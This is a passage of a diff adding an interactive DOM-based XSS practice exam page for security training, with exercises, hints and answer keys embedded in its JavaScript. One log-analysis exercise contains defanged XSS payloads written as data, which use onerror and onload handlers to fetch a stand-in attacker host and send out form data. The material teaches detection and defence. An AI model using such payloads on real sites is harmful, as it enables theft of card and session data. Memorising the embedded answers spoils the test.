@@ -1,0 +1,1479 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<link rel="icon" href="../../../assets/img/logo.png" type="image/png">
+<title>DOM-based XSS — HARD practice exam</title>
+<script type="application/json" id="cm-exercise-meta">
+{
+  "topicId": "dom-based-xss",
+  "batch": 3,
+  "title": "DOM-based XSS \u2014 HARD practice exam",
+  "difficulty": "hard",
+  "questionCount": 16,
+  "estimatedMinutes": 65,
+  "passMark": 70
+}
+</script>
+<style>
+:root{
+  --bg:#0b1220; --bg2:#0f1a2e; --card:#111e33; --card2:#0e1930;
+  --line:#24364f; --line2:#31465f;
+  --tx:#e8eef7; --tx2:#a9b8cc; --tx3:#7f92ab;
+  --blue:#4da3ff; --blue-bg:#12253d;
+  --amber:#ffb84d; --amber-bg:#2e2412;
+  --green:#3ecf8e; --green-bg:#11291e;
+  --red:#ff6b6b; --red-bg:#2e1416;
+  --orange:#ff9350;
+  --mono:'Cascadia Mono','Consolas','Menlo','DejaVu Sans Mono',monospace;
+}
+*{box-sizing:border-box}
+html,body{margin:0;padding:0}
+body{background:var(--bg);color:var(--tx);font:16px/1.55 'Segoe UI',system-ui,-apple-system,Arial,sans-serif;-webkit-font-size-adjust:100%}
+button{font:inherit;cursor:pointer}
+:focus-visible{outline:3px solid var(--blue);outline-offset:2px}
+@media (prefers-reduced-motion: reduce){*{animation:none!important;transition:none!important}}
+
+/* ===== sticky exam header (the only header this file draws) ===== */
+#hdr{position:sticky;top:0;z-index:50;background:#0a101c;border-bottom:2px solid var(--line2);display:block}
+#hdr-row{display:flex;flex-wrap:wrap;align-items:center;gap:.5rem .9rem;padding:.5rem .9rem .25rem}
+#hdr .h-title{font-size:.85rem;color:var(--tx3);letter-spacing:.04em;text-transform:uppercase}
+#hdr .h-count{font-weight:700;font-size:1rem}
+.badge{display:inline-flex;align-items:center;gap:.35rem;font-weight:700;font-size:.8rem;
+  padding:.3rem .65rem;border-radius:999px;border:1px solid currentColor;letter-spacing:.05em}
+.badge-easy{color:var(--green);background:var(--green-bg)}
+.badge-medium{color:var(--amber);background:var(--amber-bg)}
+.badge-hard{color:var(--orange);background:#2e1d10}
+.badge-extremely-hard{color:var(--red);background:var(--red-bg)}
+.h-timer,.h-score{display:flex;flex-direction:column;line-height:1.25;min-width:7.2rem}
+.h-timer .t-big{font-weight:700;font-variant-numeric:tabular-nums;font-size:1.05rem}
+.h-mode{font-size:.72rem}
+.mode-run{color:var(--green)} .mode-mpause{color:var(--amber)} .mode-apause{color:var(--blue)}
+.h-btns{display:flex;gap:.4rem;margin-left:auto;flex-wrap:wrap}
+.hbtn{background:var(--card);border:1px solid var(--line2);color:var(--tx);border-radius:8px;
+  padding:.55rem .85rem;min-height:44px;min-width:44px;font-weight:600}
+.hbtn:disabled{opacity:.45;cursor:not-allowed}
+#nav{padding:0 .9rem .55rem;display:flex;flex-direction:column;gap:.4rem}
+#nav .progress{margin:0}
+#h-dots{display:flex;flex-wrap:wrap;gap:.3rem;align-items:center}
+.dot{width:34px;height:34px;border-radius:8px;border:1px solid var(--line2);background:var(--bg2);
+  color:var(--tx3);font-size:.8rem;font-weight:700;display:inline-flex;align-items:center;justify-content:center;padding:0}
+.dot.done{background:#122a1e;border-color:var(--green);color:var(--green)}
+.dot.part{background:var(--amber-bg);border-color:var(--amber);color:var(--amber)}
+.dot.wrong{background:#2a1417;border-color:var(--red);color:var(--red)}
+.dot.skip{background:var(--amber-bg);border-color:var(--amber);color:var(--amber)}
+.dot.cur{outline:2px solid var(--blue);outline-offset:1px;color:var(--tx)}
+.dot:disabled{cursor:default}
+.dot:not(:disabled):hover{border-color:var(--blue)}
+.dot-legend{font-size:.72rem;color:var(--tx3)}
+.dot-legend b{color:var(--tx2);font-weight:600}
+.hbtn-hint{border-color:#7a5c22;color:var(--amber)}
+.hbtn-skip{border-color:#6b3f3f;color:var(--red)}
+.hbtn-pause{border-color:#3d5a80;color:var(--blue)}
+
+/* ===== generic layout ===== */
+.wrap{max-width:980px;margin:0 auto;padding:1rem .9rem 4rem}
+h1{font-size:clamp(1.5rem,4.5vw,2.1rem);margin:.2rem 0 .6rem}
+h2{font-size:clamp(1.15rem,3.5vw,1.45rem);margin:1.2rem 0 .5rem;color:var(--tx)}
+p{margin:.5rem 0}
+.small{font-size:.85rem;color:var(--tx3)}
+.card{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:1rem 1.1rem;margin:.8rem 0}
+.chips{display:flex;flex-wrap:wrap;gap:.4rem;margin:.4rem 0 0}
+.chip{background:var(--bg2);border:1px solid var(--line2);border-radius:999px;padding:.22rem .6rem;font-size:.8rem;color:var(--tx2)}
+.theme-h{font-size:.8rem;text-transform:uppercase;letter-spacing:.08em;color:var(--blue);margin-top:.7rem}
+.btn{display:inline-flex;align-items:center;gap:.4rem;background:linear-gradient(180deg,#1b3557,#14283f);
+  color:#fff;border:1px solid var(--blue);border-radius:10px;padding:.7rem 1.3rem;min-height:44px;font-weight:700;font-size:1rem}
+.btn:disabled{opacity:.4;cursor:not-allowed}
+.btn-warn{background:linear-gradient(180deg,#5a3a14,#3f2a10);border-color:var(--amber)}
+.btn-danger{background:linear-gradient(180deg,#5a1f1f,#3d1414);border-color:var(--red)}
+.btnrow{display:flex;gap:.6rem;flex-wrap:wrap;margin:1rem 0 0}
+.progress{height:10px;background:var(--bg2);border:1px solid var(--line);border-radius:999px;overflow:hidden;margin:.6rem 0}
+.progress > i{display:block;height:100%;background:linear-gradient(90deg,var(--blue),var(--green));width:0;transition:width .5s ease}
+
+/* ===== the three mandatory blocks ===== */
+.block{border:1px solid var(--line);border-radius:12px;margin:1rem 0;overflow:hidden}
+.block-h{display:flex;align-items:center;gap:.5rem;font-weight:800;font-size:.85rem;letter-spacing:.09em;
+  text-transform:uppercase;padding:.55rem .9rem;border-bottom:1px solid var(--line)}
+.block-b{padding:.85rem .95rem}
+.blk-scen .block-h{color:var(--blue);background:var(--blue-bg)}
+.blk-scen{background:var(--blue-bg);border-left:4px solid var(--blue)}
+.blk-scen .block-b{background:#0f2136;border-top:0}
+.blk-q .block-h{color:var(--amber);background:var(--amber-bg)}
+.blk-q{background:var(--amber-bg);border-left:4px solid var(--amber)}
+.blk-q .block-b{background:#2b2210;font-weight:700;font-size:1.02rem}
+.blk-ans .block-h{color:var(--green);background:var(--green-bg)}
+.blk-ans{background:var(--card);border-left:4px solid var(--green)}
+.multi-note{font-size:.85rem;color:var(--green);font-weight:600;margin:0 0 .6rem}
+.coll-toggle{margin-left:auto;background:none;border:none;color:var(--blue);font-size:.78rem;
+  text-transform:none;letter-spacing:0;font-weight:600;padding:.2rem .4rem;min-height:44px}
+.sum-line{font-size:.85rem;color:var(--tx2);font-style:italic}
+.artefact{background:#0a1626;border:1px solid var(--line2);border-radius:10px;margin:.7rem 0;padding:.6rem .7rem}
+.artefact-h{font-size:.78rem;font-weight:700;color:var(--blue);letter-spacing:.05em;text-transform:uppercase;margin-bottom:.35rem}
+.prose{white-space:pre-wrap}
+
+/* ===== mono / log / code rendering with basic highlight ===== */
+pre.mono{font-family:var(--mono);font-size:14.5px;line-height:1.5;background:#081120;border:1px solid var(--line);
+  border-radius:8px;padding:.65rem .75rem;overflow-x:auto;margin:.4rem 0;color:#cfe0f4;white-space:pre}
+.tok-p{color:#ff8f6b} .tok-f{color:#7fd0ff} .tok-s{color:#9fe8b8} .tok-n{color:#ffd479} .tok-k{color:#c792ea} .tok-c{color:#6b7f95}
+.lnum{display:inline-block;width:2.2ch;color:var(--tx3);user-select:none}
+.clickline{display:block;width:100%;text-align:left;background:#081120;border:1px solid var(--line);border-left:4px solid var(--line2);
+  color:#cfe0f4;font-family:var(--mono);font-size:14.5px;padding:.45rem .6rem;margin:.3rem 0;border-radius:6px;min-height:44px}
+.clickline:hover{border-left-color:var(--blue)}
+.clickline.sel{border-left-color:var(--amber);background:#182a44}
+.clickline.good{border-left-color:var(--green);background:#12291d}
+.clickline.bad{border-left-color:var(--red);background:#2a1417}
+
+/* ===== options (QCM / steps) ===== */
+.opt{display:flex;align-items:flex-start;gap:.65rem;background:var(--bg2);border:1px solid var(--line);
+  border-radius:9px;padding:.7rem .8rem;margin:.45rem 0;min-height:44px}
+.opt:hover{border-color:var(--line2)}
+.opt input{margin-top:.28rem;accent-color:var(--blue);width:18px;height:18px;flex:none}
+.opt .olab{font-weight:700;color:var(--tx3);flex:none}
+.opt.sel{border-color:var(--blue);background:#13294a}
+.opt.good{border-color:var(--green);background:#122a1e}
+.opt.bad{border-color:var(--red);background:#2a1417}
+.opt code, .opts-mono .opt span.ocontent{font-family:var(--mono);font-size:14px}
+
+/* ===== chips / bins / bank widgets ===== */
+.bank{display:flex;flex-wrap:wrap;gap:.5rem;margin:.5rem 0}
+.chipbtn{background:#13294a;border:1px solid var(--blue);color:#dceaff;border-radius:999px;
+  padding:.5rem .85rem;font-size:.92rem;min-height:44px}
+.chipbtn:disabled{opacity:.35}
+.chipbtn.sel{background:var(--blue);color:#04121f;font-weight:700}
+.chipbtn.used{opacity:.35;text-decoration:line-through}
+.binwrap{display:grid;grid-template-columns:repeat(auto-fit,minmax(230px,1fr));gap:.8rem;margin:.6rem 0}
+.bin{background:#0a1626;border:2px dashed var(--line2);border-radius:10px;padding:.6rem;min-height:110px}
+.bin.bin-hot{border-color:var(--blue)}
+.bin-h{font-weight:700;font-size:.9rem;color:var(--blue);margin-bottom:.4rem}
+.bin .placed{display:flex;flex-wrap:wrap;gap:.4rem}
+.pchip{background:#1d3a25;border:1px solid var(--green);color:#d9f2e4;border-radius:999px;padding:.4rem .7rem;font-size:.88rem;min-height:44px}
+.pchip.badp{background:#3a1d20;border-color:var(--red)}
+.banklist{display:flex;flex-wrap:wrap;gap:.5rem;padding:.5rem;background:#0a1626;border:1px solid var(--line);border-radius:10px}
+
+/* ===== ordering / ranking ===== */
+.ordlist{list-style:none;margin:.5rem 0;padding:0}
+.orditem{display:flex;align-items:center;gap:.6rem;background:var(--bg2);border:1px solid var(--line);
+  border-radius:9px;padding:.55rem .7rem;margin:.4rem 0;min-height:44px}
+.orditem .oslot{font-family:var(--mono);font-weight:700;color:var(--blue);width:2ch;text-align:center}
+.orditem .otext{flex:1}
+.ordbtns{display:flex;gap:.25rem}
+.ordbtns button{background:var(--card);border:1px solid var(--line2);color:var(--tx);border-radius:6px;
+  min-width:44px;min-height:44px;font-weight:700}
+.orditem.dragging{opacity:.5}
+.orditem.good{border-color:var(--green)} .orditem.bad{border-color:var(--red)}
+
+/* ===== matching ===== */
+.mrow{display:flex;align-items:center;gap:.6rem;margin:.45rem 0;flex-wrap:wrap}
+.mrow .mlab{flex:1 1 46%;background:var(--bg2);border:1px solid var(--line);border-radius:9px;padding:.6rem .7rem;min-height:44px}
+.mrow select{flex:1 1 230px;background:#081120;color:var(--tx);border:1px solid var(--line2);border-radius:8px;
+  padding:.6rem .5rem;min-height:44px;font-size:.92rem}
+.mrow.good select{border-color:var(--green)} .mrow.bad select{border-color:var(--red)}
+
+/* ===== fill-in-the-blank ===== */
+.filltext{font-size:1.02rem;line-height:2}
+.blankbtn{font-family:var(--mono);background:#13294a;border:1px dashed var(--blue);color:#dceaff;border-radius:7px;
+  padding:.15rem .55rem;min-height:44px;min-width:5ch}
+.blankbtn.filled{border-style:solid;background:#1d3a25;border-color:var(--green)}
+.blankbtn.badf{background:#3a1d20;border-color:var(--red)}
+
+/* ===== log viewer ===== */
+.lvtools{display:flex;gap:.5rem;align-items:center;margin:.4rem 0;flex-wrap:wrap}
+.lvtools input{flex:1 1 220px;background:#081120;color:var(--tx);border:1px solid var(--line2);border-radius:8px;
+  padding:.6rem .7rem;min-height:44px;font-family:var(--mono);font-size:14px}
+.lvrow{display:flex;align-items:flex-start;gap:.55rem;background:#081120;border:1px solid var(--line);
+  border-radius:7px;padding:.45rem .6rem;margin:.3rem 0}
+.lvrow input{margin-top:.2rem;accent-color:var(--blue);width:18px;height:18px;flex:none}
+.lvrow.sel{border-color:var(--blue);background:#101f3a}
+.lvrow.good{border-color:var(--green)} .lvrow.bad{border-color:var(--red)}
+.lvrow .lvline{font-family:var(--mono);font-size:13.5px;color:#cfe0f4;word-break:break-all}
+
+/* ===== steps (branching / multi-step) ===== */
+.step-h{display:inline-flex;align-items:center;gap:.4rem;background:#13294a;color:var(--blue);border:1px solid var(--blue);
+  border-radius:999px;padding:.25rem .8rem;font-weight:700;font-size:.85rem;margin:.2rem 0 .6rem}
+.step-echo{background:#0a1626;border-left:3px solid var(--line2);padding:.5rem .7rem;border-radius:0 8px 8px 0;
+  margin:0 0 .6rem;font-size:.92rem;color:var(--tx2)}
+.persp{font-weight:800;letter-spacing:.05em;text-transform:uppercase;font-size:.8rem}
+.persp-blue{color:var(--blue)} .persp-red{color:var(--red)}
+
+/* ===== terminal ===== */
+.term{background:#05090f;border:1px solid var(--line2);border-radius:10px;font-family:var(--mono);font-size:14px;color:#bfe3c9}
+.term-scroll{padding:.6rem .7rem;max-height:260px;overflow-y:auto;white-space:pre-wrap;word-break:break-word}
+.term-line{margin:0 0 .15rem}
+.term-err{color:#ff9a9a}
+.term-ok{color:#9fe8b8}
+.term-warn{color:#ffd479}
+.term-in{display:flex;align-items:center;gap:.5rem;border-top:1px solid var(--line2);padding:.5rem .7rem}
+.term-in .prompt{color:#7fd0ff;white-space:nowrap}
+.term-in input{flex:1;background:none;border:none;color:#e6f2e9;font-family:var(--mono);font-size:14px;min-height:44px}
+.synpanel{background:#0a1626;border:1px solid var(--line2);border-radius:10px;padding:.6rem .7rem;margin:.5rem 0;font-size:.9rem}
+.synpanel h4{margin:.1rem 0 .3rem;color:var(--blue);font-size:.85rem;text-transform:uppercase;letter-spacing:.05em}
+.experex{display:flex;gap:.5rem;align-items:center;background:var(--amber-bg);border:1px solid var(--amber);
+  color:var(--amber);border-radius:10px;padding:.6rem .8rem;font-weight:700;margin:.6rem 0}
+.experex .xt{font-variant-numeric:tabular-nums;font-size:1.1rem}
+
+/* ===== feedback ===== */
+.fb{border-radius:12px;border:1px solid var(--line);margin:1rem 0;overflow:hidden}
+.fb-h{display:flex;align-items:center;gap:.5rem;font-weight:800;font-size:.95rem;letter-spacing:.06em;
+  text-transform:uppercase;padding:.6rem .9rem}
+.fb-correct{border-color:var(--green)} .fb-correct .fb-h{background:var(--green-bg);color:var(--green)}
+.fb-partial{border-color:var(--amber)} .fb-partial .fb-h{background:var(--amber-bg);color:var(--amber)}
+.fb-wrong{border-color:var(--red)} .fb-wrong .fb-h{background:var(--red-bg);color:var(--red)}
+.fb-b{padding:.8rem .95rem;background:var(--card)}
+.fb-pts{font-weight:700;margin:.1rem 0 .5rem}
+.fb ul{margin:.35rem 0 .35rem 1.1rem;padding:0}
+.fb li{margin:.25rem 0}
+.fb .sub-h{font-weight:700;margin:.6rem 0 .2rem}
+.sub-ok{color:var(--green)} .sub-bad{color:var(--red)} .sub-miss{color:var(--amber)}
+.copyrow{display:flex;align-items:center;gap:.6rem;flex-wrap:wrap;margin:.5rem 0}
+.copybtn{background:var(--card);border:1px solid var(--line2);color:var(--tx);border-radius:8px;padding:.5rem .8rem;min-height:44px}
+.study{background:var(--blue-bg);border-left:3px solid var(--blue);border-radius:0 8px 8px 0;padding:.5rem .7rem;margin-top:.6rem;font-size:.95rem}
+
+/* ===== intro / results ===== */
+.sevbanner{display:flex;align-items:center;gap:.6rem;border-radius:12px;padding:.8rem 1rem;margin:.8rem 0;font-weight:700;border:1px solid currentColor}
+.sev-easy{color:var(--green);background:var(--green-bg)} .sev-medium{color:var(--amber);background:var(--amber-bg)}
+.sev-hard{color:var(--orange);background:#2e1d10} .sev-extremely-hard{color:var(--red);background:var(--red-bg)}
+.rules li{margin:.4rem 0}
+.pass-panel{background:linear-gradient(160deg,#0f2f22,#0c1f2e);border:2px solid var(--green);border-radius:14px;padding:1.2rem;text-align:center;margin:1rem 0}
+.fail-panel{background:linear-gradient(160deg,#2f1214,#1d0f20);border:2px solid var(--red);border-radius:14px;padding:1.2rem;text-align:center;margin:1rem 0}
+.bigpct{font-size:clamp(2.4rem,8vw,3.6rem);font-weight:800}
+table.rpt{width:100%;border-collapse:collapse;margin:.6rem 0;font-size:.92rem}
+table.rpt th,table.rpt td{border:1px solid var(--line2);padding:.45rem .6rem;text-align:left;vertical-align:top}
+table.rpt th{background:var(--bg2);color:var(--tx2)}
+.tblwrap{overflow-x:auto}
+.st-correct{color:var(--green);font-weight:700} .st-partial{color:var(--amber);font-weight:700}
+.st-wrong{color:var(--red);font-weight:700} .st-skip{color:var(--tx3);font-weight:700}
+.pauseov{position:fixed;inset:0;background:rgba(4,8,15,.96);z-index:100;display:flex;align-items:center;justify-content:center;text-align:center;padding:1rem}
+.pauseov .pin{max-width:460px}
+.hidden{display:none!important}
+.blurred{filter:blur(14px);pointer-events:none;user-select:none}
+@media (max-width:640px){
+  #hdr-row{gap:.4rem .6rem}
+  #nav{padding:0 .6rem .5rem}
+  .dot{width:32px;height:32px;font-size:.74rem}
+  .h-btns{margin-left:0;width:100%}
+  .wrap{padding:.8rem .6rem 3rem}
+  pre.mono,.clickline,.lvrow .lvline{font-size:13px}
+}
+</style>
+</head>
+<body>
+<header id="hdr" class="hidden"></header>
+<main id="stage" class="wrap"></main>
+<script>
+
+'use strict';
+/* ============================== helpers ============================== */
+function $(s){return document.querySelector(s);}
+function esc(s){return String(s==null?'':s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');}
+function shuffle(a){a=a.slice();for(var i=a.length-1;i>0;i--){var j=Math.floor(Math.random()*(i+1));var t=a[i];a[i]=a[j];a[j]=t;}return a;}
+function fmtSec(s){var m=Math.floor(s/60),r=s%60;return m+':'+(r<10?'0':'')+r;}
+function el(tag,cls,html){var e=document.createElement(tag);if(cls)e.className=cls;if(html!=null)e.innerHTML=html;return e;}
+function icon(name){return {ok:'\u2713',part:'\u25D0',bad:'\u2717',skip:'\u26A0',hint:'\uD83D\uDCA1',clock:'\u23F1',eye:'\uD83D\uDC41',warn:'\u26A0',play:'\u25B6',pause:'\u23F8',shield:'\uD83D\uDEE1',flag:'\uD83C\uDFC1'}[name]||'';}
+
+/* ============================== state ============================== */
+var EXAM = {"meta": {"topicId": "dom-based-xss", "batch": 3, "title": "DOM-based XSS \u2014 HARD practice exam", "difficulty": "hard", "questionCount": 16, "estimatedMinutes": 65, "passMark": 70, "timerSeconds": 3900, "severityLabel": "HARD", "severityBlurb": "challenging exercises with near-miss answers and realistic artefact sets. The obvious answer is sometimes wrong."}, "concepts": [{"theme": "DOM XSS Fundamentals", "items": ["DOM (Document Object Model)", "Source", "Sink", "Tainted data flow", "First-order vs second-order DOM XSS", "Fragment-based delivery", "Server-side blindness (zero server visibility)", "DOM XSS vs reflected vs stored XSS"]}, {"theme": "Sources & Sinks", "items": ["location.hash", "location.search", "window.name", "document.referrer", "postMessage handlers", "localStorage", "innerHTML / outerHTML", "document.write", "eval() and string-based setTimeout", "jQuery .html()", "javascript: URL and attribute sinks"]}, {"theme": "Attacks & Payloads", "items": ["Payload context crafting", "Event handlers (onerror, onload)", "Polyglot payloads", "Filter bypass", "Mutation XSS (mXSS)", "DOM clobbering", "Prototype pollution gadgets", "Self-XSS", "JSONP abuse", "WAF evasion via fragments"]}, {"theme": "Detection & Testing", "items": ["Taint analysis", "Semgrep / CodeQL (SAST)", "DAST scanners", "Burp Suite DOM Invader", "Browser DevTools debugging", "CSP report-only monitoring", "Bug bounty triage", "Manual code review"]}, {"theme": "Prevention & Secure Coding", "items": ["textContent and safe sink APIs", "Sink-context output encoding", "DOMPurify sanitisation", "Content Security Policy (nonce, strict-dynamic)", "Trusted Types", "URL allow-listing", "Framework auto-escaping (React, Vue, Angular)", "OWASP XSS Prevention Cheat Sheet"]}, {"theme": "Response & Governance", "items": ["Incident triage and containment", "Evidence handling", "CVSS scoring and CWE-79", "OWASP Top 10 A03 / ASVS V5", "MITRE ATT&CK T1059.007", "PCI DSS 6.2.4", "Pentest report deliverables", "httpOnly cookies and impact limits", "WAF limitations"]}], "intro": ["You will learn what DOM-based XSS is and how to find it, fix it, and respond to it.", "Start with the basics. The DOM is the browser's live map of the page. Your JavaScript can read it and change it. In a DOM-based XSS flaw, the page's own JavaScript takes data from a user-controlled place (we call that a source, for example the part of the URL after the # sign) and writes it straight into the page through a dangerous API (we call that a sink, for example innerHTML). The payload is code the attacker put inside the link.", "The key fact is this: the attack happens fully inside the browser. The data often travels in the URL fragment, the part after #, and browsers never send that part to the web server. So the server logs look clean, and a web application firewall (WAF, a filter that inspects traffic at the server) never sees the payload. This is why DOM XSS is easy to miss with server-side tools alone.", "Where do you meet this topic in real work? A SOC analyst (the team that watches alerts) triages reports of strange pop-ups or redirects and checks if a link with a payload was sent to users. An incident responder (IR) contains client-side skimmers that steal card data while the customer types. A pentester or red teamer finds the flaw, crafts a payload for the right context, and proves the impact in an authorised test. An application security engineer fixes the sink, adds a Content Security Policy (CSP, a browser rule set that can block injected scripts), and may enable Trusted Types (a browser feature that forbids unsafe string writes into the DOM). A GRC analyst (governance, risk and compliance) writes the secure coding policy and maps the issue to standards like the OWASP Top 10 (A03 Injection), CWE-79, and PCI DSS 6.2.4 for payment systems.", "Which tools do teams use? Browser DevTools to watch sources and sinks step by step. Burp Suite with DOM Invader to inject test values into every source automatically. Semgrep or CodeQL to scan source code with taint analysis, which follows user data from source to sink. DOMPurify to clean HTML before it is written into the page. DAST scanners for black-box testing, knowing they often miss fragment payloads.", "Which documents and deliverables belong to this topic? Pentest findings with evidence and a CVSS score, incident reports, remediation tickets, secure coding standards, and policy updates. Daily tasks include reviewing new frontend code, checking scanner results, hunting for beacons to attacker domains, and advising developers on safe APIs such as textContent instead of innerHTML.", "The risks are real. A successful DOM XSS run can steal session cookies (httpOnly flags make that harder, not impossible to work around), log every keystroke, show a fake login form, or quietly rewrite a checkout page to skim payment details. Attack groups have used exactly these client-side tricks against large online shops.", "In this exam you will practise all of this at the tier named in the banner above. Read each scenario like a real shift task, answer, and study the feedback. That is how you master DOM-based XSS."], "introRules": ["This exam has 16 exercises. Every exercise is worth 100 points. The passing score is 70%.", "Exercises come in many forms: multiple choice, drag and drop, ordering, matching, fill-in-the-blank, log analysis with a filter box, branching decisions, and up to two simulated terminal exercises. Follow the three labelled blocks on every screen: SCENARIO, QUESTION, YOUR ANSWER.", "Some exercises have more than one correct element (multi-answer). They are graded with partial credit. The rule in plain words: if you find some of the correct answers, you get some of the points. Wrong picks cancel right picks. Example: 3 of 4 correct found, no wrong picks, means 75 points. Selecting everything is not a winning strategy, because every wrong pick cancels one right pick.", "Single-answer exercises are all-or-nothing: 100 or 0 points.", "You may press Hint once per exercise. A hint costs 10% of that exercise's maximum: your earned points on it are multiplied by 0.9. Using a hint does NOT pause the timer.", "Timer: this HARD tier gives you 65 minutes total. The header always shows the timer mode: running, paused by you, or paused for feedback.", "Manual pause: press Pause when you need a break. The exercise is hidden while you are paused, so you cannot read it for free. Press Resume to continue.", "Automatic pause on Check: when you press Check, the timer stops at once so you can study the feedback with no time pressure. Everything stays readable. The timer starts again the moment you press Next. This is explained again in B1 words: pressing Check gives you free reading time; pressing Next puts you back under time.", "Skip: every exercise has a Skip button. Skipping is free and does not pause the timer. Before the exam ends you get a Review skipped exercises screen where you can return to any skipped one and answer it, as long as the timer still runs. If you finish with skipped exercises left unanswered, they are excluded from the score: they add nothing to your points and nothing to the total. You cannot submit an exam with zero answered exercises: if you skip everything, the exam refuses to submit and asks you to answer at least one.", "Navigator and progress: the header shows a progress bar that fills as you answer, plus one numbered button per exercise. The numbers are marked answered (\u2713), partial (\u25d0), wrong (\u2717) or skipped (\u26a0), and unanswered or skipped numbers are clickable so you can jump back and forth while the timer runs. The Revise button opens the skipped-exercise review at any time.", "The header shows your live score as points earned over points possible from answered exercises only.", "Severity of this file: HARD. challenging exercises with near-miss answers and realistic artefact sets. The obvious answer is sometimes wrong.", "All indicators in this exam are defanged on purpose (for example hxxps://evil[.]example and 10[.]0[.]0[.]1). That is a professional habit that keeps real hosts out of documents. Terminal exercises are simulations; nothing real is executed."], "exercises": [{"id": "H01", "theme": "Prevention & Secure Coding", "kind": "qcm", "multi": false, "title": "Sanitiser versus escaping versus textContent", "scenario": {"summary": "Rich-text biography field: pick the control that fits the requirement", "prose": "The product team requires that user biographies keep bold, italic and lists. The current code is el.innerHTML = userBio. Three proposals reached the review board. Proposal 1: switch to textContent. Proposal 2: escape all HTML entities, then assign to innerHTML. Proposal 3: sanitise with a dedicated HTML sanitiser configured to keep the allowed tags, then assign to innerHTML. The marketing page also receives biography links as URL fragments, so payloads may arrive without ever touching the server."}, "question": "Which proposal is correct for this requirement?", "hint": "The requirement itself rules out one proposal; another one survives in a different context but not here.", "explain": {"why": "Only a configured sanitiser keeps the required formatting while stripping executable markup. textContent destroys the formatting the product needs, and escaping turns tags into visible literal text, also breaking the requirement.", "study": "Sanitise for rich HTML sinks; escape for plain contexts; use textContent when no markup is needed. Match the control to the sink context."}, "widget": {"options": [{"t": "Sanitise with a configured HTML sanitiser, then innerHTML", "correct": true, "why": "Keeps allowed formatting, strips executable markup."}, {"t": "Switch the sink to textContent and drop all formatting", "correct": false, "why": "Safest overall, but it deletes the formatting the product requires \u2014 a non-starter here, even though it is the right answer for plain-text sinks."}, {"t": "Escape all entities first, then assign to innerHTML", "correct": false, "why": "Escaping then parsing renders literal tags as text: no formatting survives, so the requirement fails."}, {"t": "Block payloads at the WAF and keep the rendering code as it is", "correct": false, "why": "Fragment-delivered payloads never reach the WAF, and the code keeps its dangerous sink."}], "kind": "qcm"}}, {"id": "H02", "theme": "Detection & Testing", "kind": "logviewer", "multi": true, "title": "Three rows that prove exploitation", "scenario": {"summary": "Proxy and browser telemetry, one true exploitation chain, one loud but benign sweep", "prose": "A card-brand merchant reports redirects on checkout. You have proxy logs plus browser telemetry for one hour. Some rows look alarming but are a scheduled internal scanner sweep (same internal client, identical query payloads, every 10 minutes). One chain is real: a victim session receives a shortened link, executes a fragment payload, and beacons card data out.", "artefacts": [{"label": "ARTEFACT 1 \u2014 combined telemetry", "kind": "log", "content": "09:02:11 GET /pay#<img src=x onerror=fetch('hxxps://evil[.]example/c?d='+form.value)> session=V-88213 client=198[.]51[.]100[.]23\n09:02:40 POST hxxps://evil[.]example/collect body=cc_first6=411111;session=V-88213 client=198[.]51[.]100[.]23\n09:05:02 GET /pay?q=<script>alert(1)<\/script> 404 client=10[.]0[.]5[.]11\n09:15:03 GET /pay?q=<script>alert(1)<\/script> 404 client=10[.]0[.]5[.]11\n09:25:04 GET /pay?q=<script>alert(1)<\/script> 404 client=10[.]0[.]5[.]11\n09:26:30 GET /assets/logo.svg 200 client=198[.]51[.]100[.]23\n09:33:58 GET /pay#<svg onload=fetch('hxxps://evil[.]example/k?k=1')> session=V-90477 client=203[.]0[.]113[.]99\n09:34:20 POST hxxps://evil[.]example/collect body=k=1;session=V-90477 client=203[.]0[.]113[.]99"}]}, "question": "Select the three rows that together prove a real victim exploitation chain.", "hint": "A real chain has delivery, execution and an outbound beacon from the same session. Loud repeated scans from one internal address are noise.", "explain": {"why": "Rows 1 and 3 show fragment delivery to two victim sessions, rows 2 and 4 show matching beacons. One full chain (delivery plus beacon) is what proves exploitation; pick the three rows forming one coherent chain per the scoring: the delivery row, its beacon, and the second delivery that shows scope. The repeated q= scans come from the internal scanner 10[.]0[.]5[.]11: alarming to read, benign in context.", "study": "Correlate by session and time, and ask who owns the client address before judging a payload-bearing row."}, "widget": {"rows": [{"line": "09:02:11 GET /pay#<img src=x onerror=fetch('hxxps://evil[.]example/c?d='+form.value)> session=V-88213 client=198[.]51[.]100[.]23", "evidence": true, "why": "Fragment delivery to a victim session.", "shortLine": "09:02:11 GET /pay#<img fetch(exil)> session=V-88213"}, {"line": "09:02:40 POST hxxps://evil[.]example/collect body=cc_first6=411111;session=V-88213 client=198[.]51[.]100[.]23", "evidence": true, "why": "The matching beacon: card data left with the same session.", "shortLine": "09:02:40 POST evil[.]example/collect session=V-88213"}, {"line": "09:33:58 GET /pay#<svg onload=fetch('hxxps://evil[.]example/k?k=1')> session=V-90477 client=203[.]0[.]113[.]99", "evidence": true, "why": "A second victim session: proof this is not a one-off.", "shortLine": "09:33:58 GET /pay#<svg onload=fetch(exil)> session=V-90477"}, {"line": "09:05:02 GET /pay?q=<script>alert(1)<\/script> 404 client=10[.]0[.]5[.]11", "evidence": false, "why": "Internal scanner sweep, repeated on schedule; query-channel and 404 anyway.", "shortLine": "09:05:02 GET /pay?q=<script> (scanner)"}, {"line": "09:15:03 GET /pay?q=<script>alert(1)<\/script> 404 client=10[.]0[.]5[.]11", "evidence": false, "why": "Same scanner, next scheduled run.", "shortLine": "09:15:03 GET /pay?q=<script> (scanner)"}, {"line": "09:25:04 GET /pay?q=<script>alert(1)<\/script> 404 client=10[.]0[.]5[.]11", "evidence": false, "why": "Same scanner again \u2014 alarming text, benign owner.", "shortLine": "09:25:04 GET /pay?q=<script> (scanner)"}, {"line": "09:26:30 GET /assets/logo.svg 200 client=198[.]51[.]100[.]23", "evidence": false, "why": "Normal asset fetch inside the victim session.", "shortLine": "09:26:30 GET /assets/logo.svg"}], "kind": "logviewer"}}, {"id": "H03", "theme": "Sources & Sinks", "kind": "steps", "multi": true, "title": "Two components, one exploitable", "scenario": {"summary": "Correlate two components and pick the vulnerable line and reason", "prose": "Search results render twice. Component A builds rows with DOM APIs. Component B builds the same rows as one HTML string for speed. The search term travels in the URL query. QA says both components behave identically in manual tests with quotes and angles \u2014 yet only one of them is exploitable.", "artefacts": [{"label": "ARTEFACT 1 \u2014 component A 